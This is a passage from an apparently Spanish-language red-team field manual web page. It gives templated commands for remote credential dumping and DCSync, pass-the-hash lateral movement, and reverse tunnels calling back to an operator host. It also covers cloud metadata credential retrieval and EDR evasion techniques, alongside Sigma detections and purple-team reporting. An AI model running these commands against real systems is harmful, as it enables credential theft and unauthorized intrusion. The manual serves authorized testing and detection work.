+              <span class="code-label"><span class="code-lang">IMPACKET / LSASSY / DONPAPI</span> Extracción remota y auditoría DPAPI</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Volcado remoto de SAM, LSA secrets y caché de dominio con permisos de administrador local
+impacket-secretsdump {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{TARGET_IP}}
+
+# Auditoría DCSync contra Domain Controller (requiere derechos DS-Replication-Get-Changes-All)
+impacket-secretsdump -just-dc-ntlm {{DOMAIN}}/{{USER}}:'{{PASS}}'@{{DC_IP}}
+
+# Auditoría remota de LSASS y DPAPI (Credential Manager, navegadores, claves maestras)
+lsassy -d {{DOMAIN}} -u '{{USER}}' -p '{{PASS}}' {{TARGET_IP}}
+donpapi collect -u '{{USER}}' -p '{{PASS}}' -d {{DOMAIN}} {{TARGET_IP}}</pre>
+          </div>
+
+          <h3 id="sub-lateral-exec">2. Canales de Movimiento Lateral y Uso de Hashes/Tickets</h3>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">WINRM / IMPACKET / RDP</span> Administración remota con Pass-the-Hash y Kerberos</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Evil-WinRM (Puertos 5985 HTTP / 5986 HTTPS) con contraseña o NT Hash
+evil-winrm -i {{TARGET_IP}} -u '{{USER}}' -H '{{HASH}}'
+evil-winrm -i {{TARGET_IP}} -u '{{USER}}' -p '{{PASS}}' -S   # Con SSL (5986)
+
+# Impacket wmiexec (RPC 135 + WMI, sin crear servicio como PsExec)
+impacket-wmiexec -hashes :{{HASH}} {{DOMAIN}}/{{USER}}@{{TARGET_IP}}
+
+# Impacket dcomexec (MMC20.Application / ShellWindows)
+impacket-dcomexec -hashes :{{HASH}} {{DOMAIN}}/{{USER}}@{{TARGET_IP}}
+
+# Uso de Ticket Kerberos (.ccache) previamente obtenido (Pass-the-Ticket)
+export KRB5CCNAME=/tmp/ticket.ccache
+impacket-wmiexec -k -no-pass {{DOMAIN}}/{{USER}}@srv01.{{DOMAIN}}
+
+# RDP con Restricted Admin Mode (Pass-the-Hash sin contraseña en claro)
+xfreerdp /v:{{TARGET_IP}} /u:{{USER}} /d:{{DOMAIN}} /pth:{{HASH}} /cert:ignore</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 09: PIVOTING & TUNNELING -->
+        <section class="guide-section" id="sec-pivoting">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 13 // Segmentación &amp; Rutas Internas</span>
+              <h2>Pivoting &amp; Tunneling de Red</h2>
+            </div>
+            <span class="badge badge-cyan">Ligolo-ng / Chisel / SSH</span>
+          </div>
+
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-ligolo">Ligolo-ng (Capa 3 TUN)</button>
+              <button class="tab-btn" type="button" data-tab="tab-chisel">Chisel (SOCKS5 HTTP)</button>
+              <button class="tab-btn" type="button" data-tab="tab-ssh">SSH &amp; Netsh Nativo</button>
+            </div>
+
+            <div class="tab-panel active" id="tab-ligolo">
+              <p style="font-size:0.9rem;color:var(--text-secondary);">
+                <strong>Ligolo-ng</strong> crea una interfaz TUN virtual en la máquina del operador, eliminando la necesidad de <code>proxychains</code> y permitiendo tráfico ICMP, escaneos SYN (<code>nmap -sS</code>) y herramientas nativas de forma directa y rápida.
+              </p>
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">LIGOLO-NG</span> Configuración paso a paso (Operador + Agente)</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># 1. [Operador] Crear interfaz TUN y levantar proxy TLS (puerto por defecto 11601)
+sudo ip tuntap add user $USER mode tun ligolo
+sudo ip link set ligolo up
+./proxy -selfcert
+
+# 2. [Equipo Salto] Conectar el agente hacia el operador
+./agent -connect {{LHOST}}:11601 -ignore-cert
+
+# 3. [Consola Ligolo del Operador] Seleccionar sesión y enrutar subredes internas
+ligolo-ng &gt; session
+ligolo-ng &gt; autoroute     # O manualmente: sudo ip route add 172.16.20.0/24 dev ligolo
+ligolo-ng &gt; start
+
+# 4. Listener inverso en el agente (para recibir callbacks desde subred interna hacia operador)
+ligolo-ng &gt; listener_add --addr 0.0.0.0:8443 --to 127.0.0.1:{{LPORT}} --tcp</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-chisel">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">CHISEL + PROXYCHAINS</span> Túnel SOCKS5 reverso y Port Forwarding</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># 1. [Operador] Iniciar servidor Chisel en modo reverso
+chisel server -p 8000 --reverse
+
+# 2. [Equipo Salto] Conectar cliente abriendo SOCKS5 en 127.0.0.1:1080 del operador
+./chisel client {{LHOST}}:8000 R:socks
+
+# 3. [Operador] Asegurar en /etc/proxychains4.conf: "socks5 127.0.0.1 1080"
+proxychains -q nxc smb 172.16.20.0/24 -u '{{USER}}' -p '{{PASS}}'
+proxychains -q nmap -sT -Pn --top-ports 100 172.16.20.10
+
+# Port Forwarding específico (exponer puerto interno 3306 en localhost:3306 del operador)
+./chisel client {{LHOST}}:8000 R:3306:172.16.20.50:3306</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-ssh">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">SSH / NETSH</span> Túneles nativos sin binarios adicionales</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Proxy SOCKS dinámico vía SSH
+ssh -N -D 1080 {{USER}}@{{TARGET_IP}}
+
+# Local Port Forwarding (acceder a 172.16.20.50:8080 mediante localhost:9090)
+ssh -N -L 9090:172.16.20.50:8080 {{USER}}@{{TARGET_IP}}
+
+# Salto múltiple transparente con ProxyJump
+ssh -J {{USER}}@jump1,{{USER}}@jump2 {{USER}}@internal-host
+
+# Windows nativo (administrador): redirección de puertos con netsh
+netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=172.16.20.50</pre>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 10: LINUX, CONTAINERS & CLOUD -->
+        <section class="guide-section" id="sec-linux-cloud">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 14 // Entornos UNIX, Kubernetes &amp; Multi-Cloud</span>
+              <h2>Linux, Contenedores &amp; Cloud (Entra ID / AWS)</h2>
+            </div>
+            <span class="badge badge-purple">Hybrid Cloud</span>
+          </div>
+
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-linux">Linux PrivEsc &amp; Enum</button>
+              <button class="tab-btn" type="button" data-tab="tab-k8s">Contenedores &amp; K8s</button>
+              <button class="tab-btn" type="button" data-tab="tab-cloud">Entra ID &amp; AWS</button>
+            </div>
+
+            <div class="tab-panel active" id="tab-linux">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">LINUX AUDIT</span> Enumeración manual rápida, Capabilities, SUID y pspy</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Privilegios sudo, grupo docker/lxd/adm e información del kernel
+id; sudo -l; uname -a; cat /etc/os-release
+
+# Localizar binarios SUID/SGID y Linux Capabilities asignadas
+find / -perm -4000 -type f 2&gt;/dev/null
+getcap -r / 2&gt;/dev/null
+
+# Revisar servicios systemd escribibles y tareas programadas (cron)
+find /etc/systemd/system/ -writable 2&gt;/dev/null
+ls -la /etc/cron* /var/spool/cron/crontabs 2&gt;/dev/null
+
+# Monitorizar procesos ejecutados por root/cron sin privilegios usando pspy64
+./pspy64 -pf -i 1000
+
+# Auditoría integral automatizada con LinPEAS
+./linpeas.sh -a &gt; /tmp/linpeas_report.txt</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-k8s">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">KUBERNETES / DOCKER</span> Auditoría de aislamiento de contenedores y RBAC</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Comprobar si el proceso corre dentro de contenedor y capacidades asignadas (CapEff)
+cat /proc/1/cgroup; grep CapEff /proc/self/status
+
+# Verificar acceso al socket de Docker o token de ServiceAccount de Kubernetes
+ls -la /var/run/docker.sock /var/run/secrets/kubernetes.io/serviceaccount/
+
+# Enumerar permisos RBAC del ServiceAccount actual en Kubernetes
+kubectl auth can-i --list
+
+# Auditoría post-explotación de clúster Kubernetes con Peirates
+./peirates -s https://kubernetes.default.svc:443
+
+# Verificar acceso a metadatos cloud desde el pod/instancia (IMDSv1 vs IMDSv2)
+curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/</pre>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-cloud">
+              <div class="code-card">
+                <div class="code-header">
+                  <span class="code-label"><span class="code-lang">ENTRA ID / AWS</span> ROADtools, AADInternals, Pacu y Prowler</span>
+                  <button class="copy-btn" type="button">Copiar</button>
+                </div>
+                <pre class="code-block"># Microsoft Entra ID: recolección de grafo de identidades con ROADtools
+roadrecon auth -u '{{USER}}@{{DOMAIN}}' -p '{{PASS}}'
+roadrecon gather
+roadrecon ui   # Lanza interfaz web local en 127.0.0.1:5000
+
+# AADInternals (PowerShell): reconocimiento de federación y detalles del tenant
+Get-AADIntTenantID -DomainName "{{DOMAIN}}"
+Get-AADIntTenantDetails -DomainName "{{DOMAIN}}"
+
+# AWS: auditoría de permisos IAM y rutas de escalada con Pacu
+python3 pacu.py
+# Pacu &gt; import_keys | run iam__enum_permissions | run iam__privesc_scan
+
+# Auditoría CIS multi-cloud Read-Only con Prowler
+prowler aws --severity critical high</pre>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 11: EVASIÓN, TELEMETRÍA & PURPLE TEAMING -->
+        <section class="guide-section" id="sec-evasion">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 15 // Arquitectura EDR, Telemetría &amp; Validación</span>
+              <h2>Evasión Moderna, OPSEC &amp; Purple Teaming</h2>
+            </div>
+            <span class="badge badge-amber">EDR / ATT&amp;CK / Sigma</span>
+          </div>
+
+          <p>
+            Los EDR modernos combinan ganchos en modo usuario (<em>user-land API hooking</em> sobre <code>ntdll.dll</code>), proveedores de kernel mediante callbacks, <strong>ETW-Ti (Threat Intelligence)</strong>, escaneo de memoria y análisis de pila de llamadas (<em>call stack</em>). Comprender estos mecanismos permite tanto evaluar la madurez real del EDR durante un ejercicio Red Team como diseñar detecciones sólidas en el handover <strong>Purple Team</strong>.
+          </p>
+
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Indirect Syscalls</h4><span class="badge badge-red">NTDLL / SSN</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                A diferencia de los <em>Direct Syscalls</em> (que ejecutan la instrucción <code>syscall</code> fuera de regiones firmadas, generando alertas de <code>RIP</code> anómalo), los <em>Indirect Syscalls</em> resuelven el <em>System Service Number</em> (SSN) dinámicamente y saltan a la instrucción <code>syscall; ret</code> legítima dentro de <code>ntdll.dll</code>.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Call Stack &amp; Module Stomping</h4><span class="badge badge-amber">Memoria</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                Los escáneres de memoria (como <em>Hunt-Sleeping-Beacons</em>) inspeccionan regiones <code>MEM_PRIVATE</code> ejecutables y la pila de retorno de los hilos. Técnicas como <em>Module Stomping</em> alojan código sobre secciones respaldadas por DLLs firmadas, mientras <em>Sleep Obfuscation</em> (Ekko/Foliage/Zilean) cifra el heap en reposo.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">BOFs &amp; Ejecución In-Process</h4><span class="badge badge-cyan">OPSEC</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                Los <strong>Beacon Object Files (BOFs)</strong> son archivos objeto C compilados que se ejecutan dentro del propio proceso del agente C2. Evitan el patrón clásico <em>fork-and-run</em> (crear procesos hijos como <code>cmd.exe</code> o <code>rundll32.exe</code>), reduciendo drásticamente la telemetría de creación de procesos (Sysmon ID 1).
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">AMSI / ETW — el dilema OPSEC</h4><span class="badge badge-red">Tampering</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                Parchear <code>amsi.dll</code> (AmsiScanBuffer) o <code>ntdll!EtwEventWrite</code> silencia telemetría, pero el acto de parchear memoria de esas DLLs es <em>en sí mismo</em> una firma de alta fidelidad y la pérdida de eventos ETW es anómala. OPSEC: evalúa si realmente necesitas lanzar algo que AMSI vería; a menudo la ejecución in-process lo vuelve innecesario.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Unhooking &amp; Hardware Breakpoints</h4><span class="badge badge-amber">User-land</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                Restaurar una <code>ntdll.dll</code> limpia (desde disco o KnownDlls) elimina los hooks del EDR en modo usuario. Alternativas más sigilosas usan <em>hardware breakpoints</em> (registros DR) para interceptar sin reescribir código, dejando las páginas intactas frente a escáneres de integridad.
+              </p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Guardrails &amp; Payload Staging</h4><span class="badge badge-emerald">Contención</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">
+                Ciñe el payload al alcance: cifrado atado al entorno (domain/username/GUID como clave de descifrado — <em>environmental keying</em>) para que no detone ni sea analizable fuera del objetivo autorizado. Protege al cliente, al sandbox de terceros y la OPSEC de la operación simultáneamente.
+              </p>
+            </div>
+          </div>
+
+          <h3 id="sub-purple">Purple Teaming, Atomic Red Team &amp; Métricas (MTTD / MTTC)</h3>
+          <div class="callout tip">
+            <span class="callout-title">Valor real de la operación: de Hallazgo a Detección</span>
+            Tras concluir la fase encubierta, el Red Team ejecuta pruebas reproducibles (por ejemplo con <strong>Atomic Red Team</strong>) junto al SOC para medir:
+            <strong>MTTD</strong> (<em>Mean Time to Detect</em>: tiempo desde la ejecución técnica hasta la alerta en SIEM/EDR) y <strong>MTTC</strong> (<em>Mean Time to Contain</em>: tiempo hasta el triaje y contención). Cada brecha se documenta con su regla <strong>Sigma</strong>, configuración <strong>Sysmon</strong> o política de hardening correspondiente.
+          </div>
+
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">POWERSHELL / SIGMA</span> Validación atómica controlada y ejemplo de regla Sigma defensiva</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># Validación reproducible con Atomic Red Team (ej. T1087.002 - Domain Account Discovery)
+Invoke-AtomicTest T1087.002 -ShowDetailsBrief
+Invoke-AtomicTest T1087.002 -TestNumbers 1
+
+# Ejemplo de regla Sigma entregable en Purple Team (Detección de Certipy / Solicitud SAN anómala)
+# title: Potential AD CS ESC1 Certificate Request with Custom SAN
+# logsource: { product: windows, service: security }
+# detection:
+#   selection:
+#     EventID: 4886
+#     Attributes|contains: 'SAN:'
+#   condition: selection</pre>
+          </div>
+        </section>
+
+        <!-- SECTION 12: ARSENAL DE HERRAMIENTAS -->
+        <section class="guide-section" id="sec-arsenal">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 16 // Directorio Filtrable</span>
+              <h2>Arsenal de Herramientas Red Team</h2>
+            </div>
+            <span class="badge badge-cyan">Sintaxis Adaptada a tus Variables</span>
+          </div>
+
+          <div class="filter-bar">
+            <input type="text" class="filter-input" id="toolSearchInput" placeholder="Filtrar herramientas por nombre, protocolo, categoría o comando (ej. certipy, bloodhound, aws)..." />
+          </div>
+          <div class="tabs-bar" id="toolCategoryBar"></div>
+          <div class="tool-grid" id="toolArsenalGrid"></div>
+        </section>
+
+        <!-- SECTION 13: MATRICES DE REFERENCIA -->
+        <section class="guide-section" id="sec-matrices">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 17 // Cheat Tables de Campo</span>
+              <h2>Matrices de Referencia Rápida</h2>
+            </div>
+            <span class="badge badge-emerald">Puertos · Hashcat · Telemetría</span>
+          </div>
+
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-ports">Puertos Críticos</button>
+              <button class="tab-btn" type="button" data-tab="tab-hashcat">Modos Hashcat</button>
+              <button class="tab-btn" type="button" data-tab="tab-events">Event IDs &amp; Sysmon (OPSEC)</button>
+            </div>
+
+            <div class="tab-panel active" id="tab-ports">
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr><th>Puerto</th><th>Servicio</th><th>Qué auditar en operaciones Red Team</th></tr>
+                  </thead>
+                  <tbody id="portsTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-hashcat">
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr><th>Modo</th><th>Algoritmo / Formato</th><th>Ejemplo de Estructura</th><th>Origen Típico</th></tr>
+                  </thead>
+                  <tbody id="hashcatTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+
+            <div class="tab-panel" id="tab-events">
+              <div class="table-wrap">
+                <table>
+                  <thead>
+                    <tr><th>Event ID</th><th>Fuente</th><th>Actividad detectada / Huella OPSEC</th></tr>
+                  </thead>
+                  <tbody id="eventsTableBody"></tbody>
+                </table>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 14: UTILIDADES INTERACTIVAS -->
+        <section class="guide-section" id="sec-utilidades">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 18 // Herramientas Integradas 100% Client-Side</span>
+              <h2>Utilidades Interactivas de Campo</h2>
+            </div>
+            <span class="badge badge-purple">Sin conexión externa · Offline</span>
+          </div>
+
+          <div class="tabs-container">
+            <div class="tabs-bar">
+              <button class="tab-btn active" type="button" data-tab="tab-util-transfer">Transferencia &amp; Túneles</button>
+              <button class="tab-btn" type="button" data-tab="tab-util-encoder">Encoder / Decoder &amp; JWT</button>
+              <button class="tab-btn" type="button" data-tab="tab-util-cidr">Calculadora CIDR</button>
+            </div>
+
+            <!-- Utility 1: Transfer & Tunneling -->
+            <div class="tab-panel active" id="tab-util-transfer">
+              <div class="utility-panel">
+                <p style="margin-top:0;font-size:0.9rem;color:var(--text-secondary);">
+                  Genera al instante comandos de transferencia de herramientas autorizadas y túneles usando tus <strong>Variables de Campo</strong> actuales (<code>LHOST</code>, <code>LPORT</code>, <code>USER</code>, <code>TARGET_IP</code>).
+                </p>
+                <div class="form-grid">
+                  <div class="field-group">
+                    <label for="transferType">Método / Escenario</label>
+                    <select id="transferType">
+                      <option value="py_http">Servidor HTTP Python3 (Operador)</option>
+                      <option value="impacket_smb">Servidor SMBv2 Impacket + Net Use</option>
+                      <option value="curl_dl">Descarga + SHA256 con Curl</option>
+                      <option value="ps_iwr">PowerShell Invoke-WebRequest + Hash</option>
+                      <option value="scp_up">Transferencia segura SCP / Rsync</option>
+                      <option value="ligolo_cmd">Pivoting Capa 3 con Ligolo-ng</option>
+                    </select>
+                  </div>
+                  <div class="field-group">
+                    <label for="transferFile">Archivo / Binario</label>
+                    <input type="text" id="transferFile" value="SharpHound.exe" />
+                  </div>
+                  <div class="field-group">
+                    <label for="transferDest">Ruta destino</label>
+                    <input type="text" id="transferDest" value="C:\Windows\Temp\SharpHound.exe" />
+                  </div>
+                </div>
+                <div class="code-card" style="margin-bottom:0;">
+                  <div class="code-header">
+                    <span class="code-label"><span class="code-lang">CLI</span> Comando generado</span>
+                    <button class="copy-btn" type="button">Copiar</button>
+                  </div>
+                  <pre id="transferOutput"></pre>
+                </div>
+              </div>
+            </div>
+
+            <!-- Utility 2: Encoder & JWT -->
+            <div class="tab-panel" id="tab-util-encoder">
+              <div class="utility-panel">
+                <p style="margin-top:0;font-size:0.9rem;color:var(--text-secondary);">
+                  Procesamiento local en tu navegador (ningún dato ni token JWT sale de tu equipo). Incluye codificación <strong>UTF-16LE Base64</strong> lista para <code>powershell.exe -EncodedCommand</code> e inspector de claims/expiración JWT.
+                </p>
+                <div class="form-grid">
+                  <div class="field-group">
+                    <label for="encoderMode">Operación</label>
+                    <select id="encoderMode">
+                      <option value="ps_enc">PowerShell -EncodedCommand (UTF-16LE Base64)</option>
+                      <option value="b64_enc">Base64 Encode (UTF-8)</option>
+                      <option value="b64_dec">Base64 Decode (UTF-8)</option>
+                      <option value="jwt_dec">Inspeccionar JWT (Header + Payload + Exp)</option>
+                      <option value="url_enc">URL Encode</option>
+                      <option value="url_dec">URL Decode</option>
+                      <option value="hex_enc">Texto a Hexadecimal</option>
+                    </select>
+                  </div>
+                </div>
+                <div class="field-group" style="margin-bottom:14px;">
+                  <label for="encoderInput">Entrada (Comando, Texto o Token JWT)</label>
+                  <textarea id="encoderInput" placeholder="Ej: Get-ADDomainController -Discover | Select-Object HostName"></textarea>
+                </div>
+                <div class="code-card" style="margin-bottom:0;">
+                  <div class="code-header">
+                    <span class="code-label"><span class="code-lang">OUTPUT</span> Resultado</span>
+                    <button class="copy-btn" type="button">Copiar</button>
+                  </div>
+                  <pre id="encoderOutput">// Escribe texto, comando o token arriba...</pre>
+                </div>
+              </div>
+            </div>
+
+            <!-- Utility 3: CIDR Calculator -->
+            <div class="tab-panel" id="tab-util-cidr">
+              <div class="utility-panel">
+                <p style="margin-top:0;font-size:0.9rem;color:var(--text-secondary);">
+                  Calcula rangos útiles, máscara y total de hosts para definir alcances (RoE) o rutas internas en <code>ip route</code> / Ligolo-ng.
+                </p>
+                <div class="form-grid">
+                  <div class="field-group">
+                    <label for="cidrInput">Subred CIDR</label>
+                    <input type="text" id="cidrInput" value="172.16.20.0/24" />
+                  </div>
+                </div>
+                <div class="code-card" style="margin-bottom:0;">
+                  <div class="code-header">
+                    <span class="code-label"><span class="code-lang">SUBNET</span> Cálculo IPv4</span>
+                  </div>
+                  <pre id="cidrOutput"></pre>
+                </div>
+              </div>
+            </div>
+          </div>
+        </section>
+
+        <!-- SECTION 15: CHECKLIST OPERATIVO -->
+        <section class="guide-section" id="sec-checklist">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 19 // Control de Calidad Operativo</span>
+              <h2>Checklist Interactivo de Operación</h2>
+            </div>
+            <button class="icon-btn" id="resetChecklistBtn" type="button">Reiniciar progreso</button>
+          </div>
+
+          <div class="utility-panel">
+            <div style="display:flex;justify-content:space-between;align-items:center;font-family:var(--font-mono);font-size:0.82rem;">
+              <span>PROGRESO DE LA OPERACIÓN (Guardado automáticamente en tu navegador)</span>
+              <span id="checklistProgressLabel" style="color:var(--accent-emerald);font-weight:700;">0 / 0</span>
+            </div>
+            <div class="checklist-progress">
+              <div class="checklist-progress-bar" id="checklistProgressBar"></div>
+            </div>
+            <div id="checklistContainer"></div>
+          </div>
+        </section>
+
+        <!-- SECTION 20: REPORTING & PURPLE HANDOVER -->
+        <section class="guide-section" id="sec-reporting">
+          <div class="section-header">
+            <div>
+              <span class="section-tag">Sección 20 // Entrega de Valor</span>
+              <h2>Reporting, Métricas &amp; Purple Handover</h2>
+            </div>
+            <span class="badge badge-emerald">MTTD / MTTC / ATT&amp;CK</span>
+          </div>
+
+          <p>
+            El entregable no es el compromiso del dominio: es la <strong>mejora medible de la capacidad de detección y respuesta</strong> del cliente. Un informe Red Team se estructura en dos niveles de audiencia y culmina en una sesión colaborativa (Purple) que convierte cada hallazgo en una detección.
+          </p>
+
+          <div class="card-grid">
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Informe Ejecutivo</h4><span class="badge badge-amber">C-Level</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Narrativa de negocio sin jerga: escenario de amenaza emulado, riesgo sobre las Crown Jewels, impacto potencial y recomendaciones estratégicas priorizadas. Una página de resumen y el veredicto global.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Informe Técnico</h4><span class="badge badge-cyan">SOC / IT</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">Línea temporal UTC de cada acción, mapeo MITRE ATT&amp;CK, evidencia (capturas, comandos sanitizados), causa raíz, pasos de reproducción y hardening concreto por hallazgo.</p>
+            </div>
+            <div class="card">
+              <div class="card-header"><h4 class="card-title">Attack Path Narrative</h4><span class="badge badge-red">Kill Chain</span></div>
+              <p style="font-size:0.86rem;color:var(--text-secondary);margin:0;">La historia de principio a fin: acceso inicial → foothold → escalada → lateral → Crown Jewels, con los puntos exactos donde el Blue Team detectó (o no) y por qué.</p>
+            </div>
+          </div>
+
+          <h3>Métricas que importan</h3>
+          <div class="table-wrap">
+            <table>
+              <thead>
+                <tr><th>Métrica</th><th>Definición</th><th>Qué revela</th></tr>
+              </thead>
+              <tbody>
+                <tr><td><strong>MTTD</strong></td><td>Mean Time To Detect: tiempo desde la ejecución técnica hasta la alerta en SIEM/EDR.</td><td>Visibilidad y afinado de las detecciones.</td></tr>
+                <tr><td><strong>MTTC</strong></td><td>Mean Time To Contain: tiempo hasta el triaje y la contención efectiva.</td><td>Madurez del proceso de respuesta (IR).</td></tr>
+                <tr><td><strong>Dwell Time</strong></td><td>Tiempo total que el operador permaneció sin ser expulsado del entorno.</td><td>Capacidad real de erradicación.</td></tr>
+                <tr><td><strong>Detection Rate</strong></td><td>% de TTPs ejecutados que generaron una alerta real (no solo un log).</td><td>Cobertura efectiva del heatmap ATT&amp;CK.</td></tr>
+                <tr><td><strong>Detections Created</strong></td><td>Nº de reglas Sigma/analíticas nuevas nacidas del handover.</td><td>Valor tangible y duradero del ejercicio.</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h3 id="sub-handover">Del Hallazgo a la Detección (Purple Handover)</h3>
+          <div class="callout tip">
+            <span class="callout-title">Ciclo de validación colaborativa</span>
+            Por cada TTP relevante: (1) el Red Team lo reproduce de forma controlada (p. ej. con <strong>Atomic Red Team</strong>), (2) el Blue Team verifica si existe telemetría y alerta, (3) si no la hay, se construye y prueba una regla <strong>Sigma</strong> / analítica, (4) se registra la cobertura en una capa de <strong>ATT&amp;CK Navigator</strong> y en una plataforma como <strong>VECTR</strong>. El resultado es un mapa de calor antes/después.
+          </div>
+          <div class="code-card">
+            <div class="code-header">
+              <span class="code-label"><span class="code-lang">ATT&amp;CK NAVIGATOR</span> Capa JSON de cobertura (fragmento) + regla Sigma entregable</span>
+              <button class="copy-btn" type="button">Copiar</button>
+            </div>
+            <pre class="code-block"># --- Capa ATT&CK Navigator (layer.json): verde=detectado, rojo=no detectado ---
+{
+  "name": "RT Engagement 2026 - Detection Coverage",
+  "versions": { "attack": "16", "navigator": "4.9", "layer": "4.5" },
+  "domain": "enterprise-attack",
+  "techniques": [
+    { "techniqueID": "T1558.003", "color": "#e11d48", "comment": "Kerberoasting NO detectado" },
+    { "techniqueID": "T1003.006", "color": "#10b981", "comment": "DCSync detectado por 4662 - MTTD 4min" },
+    { "techniqueID": "T1550.002", "color": "#f59e0b", "comment": "PtH: log presente, sin alerta" }
+  ]
+}
+
+# --- Regla Sigma entregable (detección de Kerberoasting por volumen RC4) ---
+# title: Potential Kerberoasting via Service Ticket Requests (RC4)
+# logsource: { product: windows, service: security }
+# detection:
+#   selection: { EventID: 4769, TicketEncryptionType: '0x17' }
+#   filter:    { ServiceName|endswith: '$' }
+#   condition: selection and not filter | count() by IpAddress &gt; 10
+# level: high</pre>
+          </div>
+
+          <div class="callout opsec">
+            <span class="callout-title">Cierre responsable</span>
+            El ejercicio no termina hasta que el <strong>cleanup</strong> está verificado con el White Team (implantes, tareas, cuentas, certificados emitidos, Shadow Credentials y reglas de reenvío revertidos) y se acuerda un <strong>retest</strong> de los hallazgos críticos. La confianza se construye dejando el entorno exactamente como se encontró.
+          </div>
+        </section>
+
+        <!-- FOOTER -->
+        <footer class="site-footer">
+          <div>
+            <strong>Red Team Field Manual</strong> · Guía de referencia técnica para operaciones autorizadas, TLPT/TIBER-EU y Purple Teaming.
+          </div>
+          <div>
+            Atajo búsqueda rápida: <span class="kbd">Ctrl + K</span> · Despliegue estático GitHub Pages
+          </div>
+        </footer>
+
+      </div>
+    </main>
+  </div>
+
+  <!-- MODAL: GLOBAL SEARCH (CTRL+K) -->
+  <div class="modal-backdrop" id="searchModal" role="dialog" aria-modal="true" aria-labelledby="searchModalTitle">
+    <div class="modal">
+      <div class="modal-header">
+        <strong id="searchModalTitle" style="font-family:var(--font-display);">Buscador Rápido de Campo</strong>
+        <button class="icon-btn" id="closeSearchBtn" type="button">ESC</button>
+      </div>
+      <div class="modal-body">
+        <input type="text" class="filter-input" id="globalSearchInput" style="width:100%;" placeholder="Busca táctica MITRE, herramienta, puerto, hashcat mode o playbook..." />
+        <div class="search-results" id="globalSearchResults"></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- MODAL: FIELD VARIABLES -->
+  <div class="modal-backdrop" id="varsModal" role="dialog" aria-modal="true" aria-labelledby="varsModalTitle">
+    <div class="modal">
+      <div class="modal-header">
+        <strong id="varsModalTitle" style="font-family:var(--font-display);">Variables Globales de Campo</strong>
+        <button class="icon-btn" id="closeVarsBtn" type="button">Cerrar</button>
+      </div>
+      <div class="modal-body">
+        <p style="font-size:0.86rem;color:var(--text-secondary);margin-top:0;">
+          Los valores que configures aquí se guardan localmente en tu navegador (<code>localStorage</code>) y sustituyen en tiempo real a los marcadores en todos los comandos de la guía.
+        </p>
+        <div class="form-grid">
